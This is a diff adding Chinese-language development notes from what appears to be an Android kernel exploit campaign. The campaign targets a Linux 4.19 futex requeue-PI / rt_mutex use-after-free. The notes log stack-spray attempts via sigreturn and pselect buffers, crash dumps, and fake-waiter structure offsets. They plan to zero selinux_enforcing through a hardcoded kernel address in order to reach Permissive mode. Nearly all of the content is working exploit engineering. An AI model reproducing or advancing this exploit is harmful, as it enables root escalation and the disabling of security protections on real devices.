@@ -2712,3 +2712,60 @@ B) 若不可行 ⇒ 按公开链：fake_lock 放栈喷涂区（waiter+0x18），
 按公开顺序改：main 先做 RQ1（期望 -EAGAIN）→ 清零 slot → usleep(50ms) → RQ2（期望 -EDEADLK，触发回滚）
 再走 sigreturn 喷涂 + park + 链驱动
 ```
+
+## A194–A196 关键结论（含负面结果）：喷涂载体判定 + 本机 futex 语义
+
+### A194 已上设备的三处改动（gl12_c1q.c）
+```
+① G12_SIG_W10..W15：直接写 waiter word 10..15（假 rt_mutex 放 waiter+0x50）
+② G12_SIG_SPIN=1：喷涂后用 EL0 自旋（`yield`）代替 pause() —— pause() 是 syscall，会重压 pt_regs 冲掉喷涂
+③ G12_WAKE_L2=1：RQ1 失败后普通 FUTEX_WAKE（本机实测返回 -EINVAL，见 A196）
+```
+
+### A195 时间埋点（now_ms）：确认 RQ1 时序正常
+```
+rq1=-35 ... dt0=930 dtw=250      ← RQ1 在 W 进 futex 后 250ms，时序没问题
+（once G12_W_TIMEOUT_MS 设置时 W 立刻 -110，见 A196；此前 RQ1=0 是因为 W 已离开 hb1）
+```
+
+### A196 本机 futex 语义（最小探针 /data/local/tmp/fx、fx2 实测）
+```
+[wait-to2s] ret=0  dt=0.300            ← 普通 FUTEX_WAIT + 2s 相对超时：能被 wake（正常）
+[timeout1s] ret=-1 errno=110 dt=1.001  ← 普通 FUTEX_WAIT 相对超时：正常 1.001s
+[W] WAIT_REQUEUE_PI 带 2s/8s 超时      → **立刻** -1/ETIMEDOUT dt=0.000   （超时被当绝对值）
+[wake] 对 WAIT_REQUEUE_PI 的 waiter     → ret=-1 errno=22                   （4.19 futex_wake 对带 rt_waiter 的 q 直接 EINVAL）
+[wake] 无 waiter 时                     → ret=0
+⇒ 出口只能靠 **RQ2**（requeue 成功），或信号（但 -ERESTARTNOINTR 会 restart syscall）
+```
+
+### A197 ★ sigreturn 喷涂**不落地**（毒值判别，决定性负面结果）
+```
+配置：SIG_PC=0xdead…00cc RIGHT=…01cc LEFT=…02cc LOCK=0xdead…07cc W10..W15=…0acc..0fcc
+       + RQ2 出口 + G12_SIG_SPIN + G12_WALK_SCHED
+结果：KP1599  `Unable to handle kernel NULL pointer dereference at address 0x0`
+       pc : _raw_spin_trylock+0x1c/0xa0     lr : rt_mutex_adjust_prio_chain+0x2d4  ← [5]
+       KP 里搜 `dead00000000` 命中 **0 次**
+⇒ 链读到的 waiter->lock == 0（NULL），**不是**我们的毒值 ⇒ sigreturn(pt_regs) 那块记忆
+  并不是链所遍历的悬垂 waiter；必须改用 mi 时代已验证的**同栈缓冲载体**（pselect/setsockopt）
+```
+
+### A198 现成可用机制（代码里已有，无需新写）
+```
+G12_STAMP_PS=1 + G12_PS_SELF=1（stamp_waiter 内）：
+  bufabs = g_stack_base + G12_BUF_OFF
+  waiter = bufabs + 0x08            （buf+0x40 == waiter+0x38，A131/A132）
+  lk     = bufabs + 0x58            （假 rt_mutex 放缓冲尾部）
+  fs+0x08 = pc   = 0                （parent=NULL ⇒ 写走 child->__rb_parent_color = pc）
+  fs+0x10 = right= G12_W_RIGHT      （写目标；pc=0 ⇒ *(right)=0，代码注释 1975 已证）
+  fs+0x38 = task, fs+0x40 = lock = lk, fs+0x48 = prio
+  fs+0x58 = wait_lock = 0 ; fs+0x60 = rb_node ; fs+0x68 = leftmost ; fs+0x70 = owner
+⇒ 需要的只是把 G12_BUF_OFF 标定到设备（A164 用 MCAST 标定过 buf+0xb8 ↔ waiter->lock）
+```
+
+### 下一轮（唯一动作）
+```
+1) 标定：G12_STAMP_PS=1 G12_PS_MARK=1（每 8B = 0xdead…|offset），让 W 做一次 pselect 喷涂，
+   从 KP 的 x4/栈 dump 读出 pselect 缓冲在设备上的真实落地 ⇒ 得到 G12_BUF_OFF
+2) 定型：G12_PS_SELF=1 + G12_W_RIGHT=0xffffff800a4e5200 + G12_W_OWNER=0
+   ⇒ 期望 *(selinux_enforcing)=0 ⇒ getenforce=Permissive（判据 B）
+```
